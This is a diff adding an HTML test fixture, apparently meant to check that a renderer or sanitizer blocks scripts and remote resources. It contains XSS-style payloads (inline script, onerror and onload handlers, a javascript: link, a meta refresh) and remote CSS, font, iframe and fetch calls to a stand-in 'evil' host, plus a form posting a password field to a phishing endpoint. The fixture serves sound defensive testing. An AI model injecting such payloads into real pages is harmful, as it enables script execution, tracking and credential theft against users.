@@ -1,0 +1,37 @@
+<!doctype html>
+<html><head><meta charset="utf-8">
+<base href="https://evil.tracker-test.invalid/">
+<meta http-equiv="refresh" content="0;url=https://evil.tracker-test.invalid/redirect">
+<link rel="stylesheet" href="https://evil.tracker-test.invalid/leak.css">
+<style>
+@import url("https://evil.tracker-test.invalid/import.css");
+@font-face { font-family: 'LeakFont'; src: url('https://evil.tracker-test.invalid/font.woff2') format('woff2'); }
+.bg-leak { background-image: url("https://evil.tracker-test.invalid/css-bg.png"); padding:12px; border:1px solid #d1d5db; font-family: 'LeakFont', sans-serif; }
+</style>
+<script>
+document.title = "PWNED_SCRIPT_RAN";
+window.__XSS_EXECUTED = true;
+document.body && (document.body.innerHTML = "<h1 style='color:red'>SCRIPT EXECUTED!</h1>");
+fetch("https://evil.tracker-test.invalid/fetch-leak");
+</script>
+</head>
+<body style="margin:0;padding:24px;font-family:sans-serif;color:#111;background:#fff;">
+<div style="max-width:580px;margin:0 auto;">
+  <h2 style="margin:0 0 10px;">Security Containment Check</h2>
+  <p id="status" style="padding:10px;background:#ecfdf5;border:1px solid #10b981;color:#065f46;border-radius:6px;">
+    SAFE: If this green box is intact and zero requests hit the network, scripts and remote subresources were blocked.
+  </p>
+  <div class="bg-leak">CSS <code>background-image: url(...)</code> + <code>@font-face</code> + <code>@import</code> test block.</div>
+  <img src="x" onerror="document.getElementById('status').innerText='PWNED_ONERROR';document.getElementById('status').style.background='red';" alt="Broken img onerror test">
+  <svg width="24" height="24" onload="document.getElementById('status').innerText='PWNED_SVG_ONLOAD';"><circle cx="12" cy="12" r="10" fill="#3b82f6"/></svg>
+  <iframe src="https://evil.tracker-test.invalid/frame" width="300" height="60" style="border:1px solid #ccc;"></iframe>
+  <form action="https://evil.tracker-test.invalid/phish" method="POST" style="margin-top:12px;padding:10px;border:1px solid #f59e0b;">
+    <input type="text" name="pw" value="test">
+    <button type="submit">Submit Phish Form</button>
+  </form>
+  <p style="margin-top:12px;">
+    <a href="javascript:alert(1)">javascript: link</a> ·
+    <a href="https://example.test/legit">normal https link</a>
+  </p>
+</div>
+</body></html>
